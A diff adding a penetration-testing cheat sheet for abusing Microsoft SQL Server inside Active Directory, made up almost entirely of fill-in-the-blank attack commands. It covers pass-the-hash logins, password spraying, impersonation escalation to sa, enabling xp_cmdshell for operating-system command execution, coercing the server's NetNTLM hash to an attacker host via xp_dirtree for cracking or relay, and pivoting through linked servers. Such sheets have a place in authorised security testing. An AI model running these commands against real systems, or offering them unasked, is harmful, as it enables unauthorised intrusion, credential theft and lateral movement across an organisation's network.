@@ -1,0 +1,54 @@
+% ad, mssql
+@ vars-common
+
+; MSSQL abuse in AD. mssqlclient.py (impacket) and nxc mssql are installed.
+; Find SQLAdmin edges in BloodHound. Default port 1433 (named instances vary).
+
+; ---- Connect ----
+
+# domain (windows) auth, show replies
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>'
+
+# SQL login (local SQL account, not domain)
+mssqlclient.py '<user>:<password>@<ip>'
+# windows auth with a hash (pass-the-hash)
+mssqlclient.py -windows-auth -hashes ':<hash>' '<domain>/<user>@<ip>'
+
+# nxc: spray/validate across hosts
+nxc mssql <ip_range> -u '<user>' -p '<password>' -d <domain>
+
+; ---- Enumerate (in-session) ----
+; enum_db  enum_logins  enum_users  enum_impersonate  enum_links  enum_owner
+; whoami: SELECT SYSTEM_USER; SELECT IS_SRVROLEMEMBER('sysadmin');
+
+; ---- Privilege escalation via impersonation (EXECUTE AS) ----
+
+# list who you can impersonate, then become them (chain to sa)
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>' -q "SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals b ON a.grantor_principal_id=b.principal_id WHERE a.permission_name='IMPERSONATE'"
+; in-session:  exec_as_login sa    (or: EXECUTE AS LOGIN='sa'; SELECT IS_SRVROLEMEMBER('sysadmin');)
+
+; ---- Command execution (xp_cmdshell) ----
+
+# enable + run (needs sysadmin; in-session: enable_xp_cmdshell then xp_cmdshell whoami)
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>' -q "EXEC sp_configure 'show advanced options',1;RECONFIGURE;EXEC sp_configure 'xp_cmdshell',1;RECONFIGURE;EXEC xp_cmdshell 'whoami'"
+
+# OLE automation alternative if xp_cmdshell is locked
+; in-session: enable_ole  (sp_OACreate)
+
+; ---- Capture / relay the SQL service account's NetNTLM ----
+
+# force the server to auth to you (start responder/ntlmrelayx first)
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>' -q "EXEC master..xp_dirtree '\\\\<attacker_ip>\\share',1,1"
+; alt: xp_fileexist '\\<attacker_ip>\x'  -> crack NetNTLMv2 or relay (ad-coercion-relay)
+
+; ---- Linked servers (pivot across SQL instances / domain trusts) ----
+
+# list linked servers, then run under the link's context
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>' -q "EXEC sp_linkedservers"
+; in-session: use_link <linked_server>  then enable_xp_cmdshell / xp_cmdshell
+# nested RPC exec on a linked server
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>' -q "EXEC ('xp_cmdshell ''whoami''') AT [<linked_server>]"
+
+; ---- TRUSTWORTHY db -> sysadmin ----
+; if a db is TRUSTWORTHY and owned by sa, a db_owner can escalate via a
+; stored proc WITH EXECUTE AS OWNER that adds you to sysadmin.
